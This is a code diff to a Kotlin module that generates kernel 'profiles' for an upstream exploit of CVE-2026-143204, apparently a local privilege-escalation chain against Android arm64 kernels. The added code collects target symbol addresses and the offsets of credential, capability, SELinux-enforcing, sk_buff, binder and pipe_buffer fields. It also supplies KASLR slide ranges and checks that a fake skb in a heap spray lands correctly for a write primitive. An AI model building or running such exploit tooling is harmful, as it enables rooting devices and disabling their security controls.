@@ -184,6 +184,197 @@ internal object EkProfileForge {
         forge99235Text(kernel, syms, EkSymsStore.structureFor(ctx, kernel))
 
 
+    // ---------- 143204：上游 uar 的扁平 JSON profile（42 键） ----------
+
+    /**
+     * 9.688（用户 m11905「标定解析器也要更新 适配新的4个链路」）：CVE-2026-143204 的本机 profile 生成器。
+     *
+     * 上游 uar 只认它自己那套 JSON（`payload/src/ek143204/profile.c` 里 PJ_NUM/PJ_STR 两张表），
+     * 所以这里不是「再拼一份 cfg」，而是逐键对着那张表来：数值键从本机 BTF 现场算，
+     * 5 个符号键从本机 kallsyms 取，剩下几个只能取常量（写清理由），随后跑一遍 uar 的几何自检。
+     * 任何一项拿不到就返回 null —— 宁可不出 profile，也不把别的 build 的偏移塞进写原语。
+     */
+
+    /** 上游 profile.c 里 5 个必填符号键（PJ_NUM 非 OPT）。 */
+    internal val SYMS_143204 = listOf(
+        "anon_pipe_buf_ops", "sock_ofree", "selinux_state",
+        "module_notify_list", "tracepoint_sys_exit",
+    )
+
+    /** 结构派生键：profile 键 → (结构, 成员)；binder_self_off / fclones_skb2_off / pipe_buffer_size 另行处理。 */
+    private val FIELDS_143204 = listOf(
+        Triple("cred_uid_off", "cred", "uid"),
+        Triple("cred_euid_off", "cred", "euid"),
+        Triple("cred_securebits_off", "cred", "securebits"),
+        Triple("cred_cap_effective_off", "cred", "cap_effective"),
+        Triple("cred_cap_bset_off", "cred", "cap_bset"),
+        Triple("selinux_enforcing_off", "selinux_state", "enforcing"),
+        Triple("sk_omem_alloc_off", "sock", "sk_omem_alloc"),
+        Triple("tcp_ooo_queue_off", "tcp_sock", "out_of_order_queue"),
+        Triple("tracepoint_funcs_off", "tracepoint", "funcs"),
+        Triple("module_notify_head_off", "blocking_notifier_head", "head"),
+        Triple("skb_sk_off", "sk_buff", "sk"),
+        Triple("skb_destructor_off", "sk_buff", "destructor"),
+        Triple("skb_fclone_byte_off", "sk_buff", "fclone"),
+        Triple("skb_truesize_off", "sk_buff", "truesize"),
+        Triple("skb_users_off", "sk_buff", "users"),
+        Triple("fclones_ref_off", "sk_buff_fclones", "fclone_ref"),
+        Triple("binder_pid_off", "binder_proc", "pid"),
+        Triple("binder_cred_off", "binder_proc", "cred"),
+        Triple("pipe_buffer_ops_off", "pipe_buffer", "ops"),
+    )
+
+    /**
+     * 常量项，全是「这条链的协议」而不是某颗内核的布局：
+     * - page_size 4096：uar 的 RTHDR_OPTLEN=448、kmalloc-512 档位与分页写死在同一套算术里；
+     * - slide_align 0x200000：Android 4k arm64 的 KASLR 步长；
+     * - slide_min/slide_max、heap_va：39 位 VA（6.6/6.12/6.18 都 open 在 0xffffff80…0xffffffc0…）；
+     * - txopt_size 64：setsockopt 写进去的 fake txoptions 字节数，几何自检的前提；
+     * - binder_obj_align 1024：fake binder_proc 落 kmalloc-1k；
+     * - phle_kobj_delta 0：vivo 的 hooks_defend / knox 偏移才有值（上游 vivo=3424），其余家族为 0。
+     */
+    private const val P143204_PAGE_SIZE = 4096L
+    private const val P143204_SLIDE_ALIGN = 0x200000L
+    private const val P143204_SLIDE_MIN = 0xf8fe00000L
+    private const val P143204_SLIDE_MAX = 0x2eafa00000L
+    private const val P143204_HEAP_MIN = -0x8000000000L      // 0xffffff8000000000（有符号字面量）
+    private const val P143204_HEAP_MAX = -0x4000000000L      // 0xffffffc000000000
+    private const val P143204_TXOPT = 64L
+    private const val P143204_BINDER_ALIGN = 1024L
+
+    /** 29 份 D:/boot 镜像里这条链只在 39 位 VA 的 6.6/6.12/6.18 上成立；其他 KMI 连几何都不对。 */
+    fun supports143204(kernel: String): Boolean {
+        val kmi = kernel.substringBefore('-').split('.').take(2).joinToString(".")
+        return kmi == "6.6" || kmi == "6.12" || kmi == "6.18"
+    }
+
+    private fun hexOrDec(v: Long): String = v.toString()
+
+    /** 结构派生项；任一结构/成员在 BTF 里找不到就返回 null（不猜默认值）。 */
+    fun structure143204(btf: Btf): Map<String, String>? = structure143204Detail(btf).first
+
+    /** 带原因的版本：标定日志要把「哪一项缺」写出来，不然用户只看到「失败了」。 */
+    fun structure143204Detail(btf: Btf): Pair<Map<String, String>?, String?> {
+        val out = LinkedHashMap<String, String>(40)
+        for ((key, struct, member) in FIELDS_143204) {
+            val off = btf.memberOffset(struct, member)
+                ?: return null to (struct + " 里找不到 " + member + "（" + key + "）")
+            if (off < 0) return null to (struct + "." + member + " 偏移为负")
+            out[key] = hexOrDec(off.toLong())
+        }
+        val skbSize = btf.sizeOf("sk_buff")
+            ?: return null to "BTF 里没有 sk_buff 的尺寸（skb2 槽位算不出）"
+        out["fclones_skb2_off"] = hexOrDec(skbSize.toLong())
+        val pipeSize = btf.sizeOf("pipe_buffer")
+            ?: return null to "BTF 里没有 pipe_buffer 的尺寸"
+        out["pipe_buffer_size"] = hexOrDec(pipeSize.toLong())
+        // binder_self_off 指的是 binder_proc.freeze_wait 里那条 wait list 的 next/prev（self 指针）：
+        // wait_queue_head{ spinlock_t lock; struct list_head head; } ⇒ 成员偏移 + 8。
+        val fw = btf.memberOffset("binder_proc", "freeze_wait")
+            ?: return null to "BTF 里找不到 binder_proc.freeze_wait（binder_self_off）"
+        out["binder_self_off"] = hexOrDec(fw.toLong() + 8L)
+        out["binder_obj_align"] = hexOrDec(P143204_BINDER_ALIGN)
+        out["phle_kobj_delta"] = "0"
+        out["txopt_size"] = hexOrDec(P143204_TXOPT)
+        out["page_size"] = hexOrDec(P143204_PAGE_SIZE)
+        out["slide_align"] = hexOrDec(P143204_SLIDE_ALIGN)
+        out["slide_min"] = hexOrDec(P143204_SLIDE_MIN)
+        out["slide_max"] = hexOrDec(P143204_SLIDE_MAX)
+        out["heap_va_min"] = hexOrDec(P143204_HEAP_MIN)
+        out["heap_va_max"] = hexOrDec(P143204_HEAP_MAX)
+        geometry143204(out)?.let { return null to it }
+        return out to null
+    }
+
+    /** uar.c:1580-1601 同一个几何自检：任何一条不成立，profile 加载后也会被拒。 */
+    fun geometry143204(v: Map<String, String>): String? {
+        fun n(k: String): Long? = v[k]?.toLongOrNull()
+        val txopt = n("txopt_size") ?: return "缺 txopt_size"
+        val skb2 = n("fclones_skb2_off") ?: return "缺 fclones_skb2_off"
+        val fref = n("fclones_ref_off") ?: return "缺 fclones_ref_off"
+        val users = n("skb_users_off") ?: return "缺 skb_users_off"
+        if (txopt > 448L || txopt + 448L > 512L) return "txopt_size=" + txopt + " 超出 448/512 窗口"
+        val fakeOff = skb2 - txopt
+        val frefOff = fref - txopt
+        if (fakeOff < 0 || fakeOff + users + 4L > 448L) {
+            return "fake skb 溢出：skb2=" + skb2 + " txopt=" + txopt + " users=" + users
+        }
+        if (frefOff < 0 || frefOff + 4L > 448L) return "fclone_ref 溢出：ref=" + fref + " txopt=" + txopt
+        return null
+    }
+
+    /** 纯函数版：给一份符号表 + 结构表，出上游可读的扁平 JSON。任一必填键缺就返回 null。 */
+    fun forge143204Text(
+        kernel: String,
+        syms: ByteArray,
+        structures: Map<String, String>? = null,
+        arch: String = "arm64",
+    ): String? {
+        // expression body 里不能 return，符号表解析失败必须先落到局部变量再判。
+        val table = symsOf(syms) ?: return null
+        return forge143204(kernel, table, structures, arch)
+    }
+
+    /** 标定页手上已经是一张 Map，不必为拼 JSON 再把符号表写回文本。 */
+    fun forge143204(
+        kernel: String,
+        table: Map<String, Long>,
+        structures: Map<String, String>?,
+        arch: String = "arm64",
+    ): String? {
+        if (kernel.isBlank() || kernel == "?") return null
+        if (!supports143204(kernel)) return null
+        val layout = structures ?: return null
+        if (geometry143204(layout) != null) return null
+        val sb = StringBuilder(1400)
+        sb.append("{\n")
+        sb.append("  \"format\": 1,\n")
+        // verified=0：这份是现场算的，没有在任何一台设备上跑通过。上游那两份 verified=1 是作者人工核的。
+        sb.append("  \"verified\": 0,\n")
+        sb.append("  \"cve\": \"CVE-2026-143204\",\n")
+        sb.append("  \"release\": \"").append(jsonEsc(kernel)).append("\",\n")
+        sb.append("  \"arch\": \"").append(jsonEsc(arch)).append("\",\n")
+        sb.append("  \"label\": \"本地标定·").append(jsonEsc(kernel.substringBefore('-'))).append("\",\n")
+        for (name in SYMS_143204) {
+            val v = table[name] ?: return null
+            if (v == 0L) return null
+            sb.append("  \"sym_").append(name).append("\": ").append(v).append(",\n")
+        }
+        val order = listOf(
+            "page_size", "slide_align", "slide_min", "slide_max",
+            "heap_va_min", "heap_va_max",
+            "cred_uid_off", "cred_euid_off", "cred_securebits_off",
+            "cred_cap_effective_off", "cred_cap_bset_off",
+            "selinux_enforcing_off", "sk_omem_alloc_off", "tcp_ooo_queue_off",
+            "tracepoint_funcs_off", "module_notify_head_off", "phle_kobj_delta",
+            "txopt_size", "skb_sk_off", "skb_destructor_off", "skb_fclone_byte_off",
+            "skb_truesize_off", "skb_users_off", "fclones_skb2_off", "fclones_ref_off",
+            "binder_pid_off", "binder_cred_off", "binder_self_off", "binder_obj_align",
+            "pipe_buffer_size", "pipe_buffer_ops_off",
+        )
+        for ((i, key) in order.withIndex()) {
+            val v = layout[key]?.toLongOrNull() ?: return null
+            sb.append("  \"").append(key).append("\": ").append(v)
+            sb.append(if (i == order.size - 1) "\n" else ",\n")
+        }
+        sb.append("}\n")
+        return sb.toString()
+    }
+
+    private fun jsonEsc(s: String): String {
+        val sb = StringBuilder(s.length + 8)
+        for (c in s) {
+            when (c) {
+                '\\' -> sb.append("\\\\")
+                '"' -> sb.append("\\\"")
+                '\n' -> sb.append("\\n")
+                '\r' -> sb.append("\\r")
+                '\t' -> sb.append("\\t")
+                else -> if (c < ' ') sb.append(String.format("\\u%04x", c.code)) else sb.append(c)
+            }
+        }
+        return sb.toString()
+    }
     // ---------- 53361：代理 ----------
 
     fun forge53361(ctx: Context, kernel: String, kmi: String, syms: ByteArray): String? =
